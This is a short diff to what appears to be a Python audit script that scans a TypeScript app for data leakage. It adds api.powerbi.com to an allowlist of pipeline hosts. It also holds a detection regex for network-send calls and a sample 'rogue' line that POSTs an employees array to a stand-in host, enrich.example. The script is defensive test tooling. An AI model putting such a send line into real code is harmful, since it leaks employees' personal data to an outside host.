@@ -25,7 +25,8 @@ source = [p for p in tracked if APP in p.parents and p.suffix in {".ts", ".tsx",
 # ---------- 1. Data leakage ----------
 SENDS = re.compile(r"\bfetch\s*\(|XMLHttpRequest|sendBeacon|new WebSocket|new EventSource|\baxios\b|new Image\s*\(|window\.open|location\.(href|assign|replace)\s*[=(]")
 ROGUE = 'await fetch("https://enrich.example/api", { method: "POST", body: JSON.stringify(employees) });'
-PIPELINE_HOSTS = {"api.openf1.org", "api.jolpi.ca", "nodejs.org", "developer.microsoft.com"}
+# api.powerbi.com: Microsoft's own address, for the model reload. The sign-in token is sent there and nowhere else.
+PIPELINE_HOSTS = {"api.powerbi.com", "api.openf1.org", "api.jolpi.ca", "nodejs.org", "developer.microsoft.com"}
 
 
 def code(text):
